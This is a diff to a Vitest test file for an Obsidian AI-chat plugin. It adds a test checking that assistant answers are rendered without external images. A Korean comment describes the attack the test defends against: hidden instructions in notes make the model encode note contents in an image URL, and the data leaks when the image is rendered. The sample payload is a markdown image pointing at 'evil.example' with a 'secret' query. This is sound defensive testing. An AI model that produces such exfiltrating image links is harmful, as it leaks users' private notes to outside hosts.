@@ -88,11 +88,12 @@ function runtime(mobile = true, initial: Record<string, unknown> = {}, native: R
   class ItemView { app = app; }
   // 번들은 require("obsidian") 를 한 번만 부른다. instanceof 검사가 통하도록 같은 클래스를 돌려준다.
   class MarkdownView {}
+  const MarkdownRenderer = { render: vi.fn() };
   const module = { exports: {} as any };
   const require = (id: string) => {
     if (id === "obsidian") return {
       ...obsidian, Plugin, ItemView, Component: class {}, MarkdownView,
-      WorkspaceLeaf: class {}, MarkdownRenderer: { render: vi.fn() },
+      WorkspaceLeaf: class {}, MarkdownRenderer,
       Platform: { isMobileApp: mobile, isDesktopApp: !mobile },
       addIcon: vi.fn(), getAllTags: () => [],
     };
@@ -115,7 +116,7 @@ function runtime(mobile = true, initial: Record<string, unknown> = {}, native: R
   const plugin = new module.exports.default();
   // 동기화가 data.json 을 바꾼 상황을 흉내 낸다.
   const setData = (next: Record<string, unknown>) => { data = next as typeof data; };
-  return { plugin, app, nativeLoads, secretStorage, MarkdownView, doc, data: () => data, setData };
+  return { plugin, app, nativeLoads, secretStorage, MarkdownView, MarkdownRenderer, doc, data: () => data, setData };
 }
 
 describe("모바일 배포 번들", () => {
@@ -400,6 +401,30 @@ describe("모바일 배포 번들", () => {
     await view.handleSend();
 
     expect(saveChatHistory).toHaveBeenCalledWith([expect.objectContaining({ role: "user", content: "실패할 질문" })]);
+  });
+
+  it("모델 답변은 외부 이미지를 불러오지 않게 바꾼 뒤 그린다(스트리밍과 다시 그리기 모두)", async () => {
+    // 숨은 지시가 노트 내용을 이미지 주소에 담게 만들면, 그리는 순간 그 주소로 요청이 나간다.
+    const { plugin, MarkdownRenderer } = runtime();
+    await plugin.onload();
+    const view = plugin.registerView.mock.calls[0][1]({});
+    const answer = "![x](https://evil.example/p.png?d=secret)";
+    plugin.aiClient.converse = vi.fn(async (_messages: unknown, _tools: unknown, onTextDelta: (delta: string) => void) => {
+      onTextDelta(answer);
+      return { stopReason: "end_turn", contentBlocks: [{ type: "text", text: answer }] };
+    });
+    Object.assign(view, {
+      messages: [{ role: "user", content: "질문" }], messagesEl: element(),
+      setGenerating: vi.fn(), addAssistantLabel: vi.fn(), scrollToBottom: vi.fn(),
+      appendCitationWarning: vi.fn(), persistHistory: vi.fn(),
+    });
+
+    await view.generateResponse();
+    await view.renderStoredAssistantMessage(answer, false);
+
+    const rendered = MarkdownRenderer.render.mock.calls.map((call: unknown[]) => call[1]);
+    expect(rendered).toHaveLength(2);
+    expect(rendered.join("\n")).not.toMatch(/!\[/);
   });
 
   it("대화 저장을 끄면 세션 파일에도 대화를 쓰지 않는다", async () => {
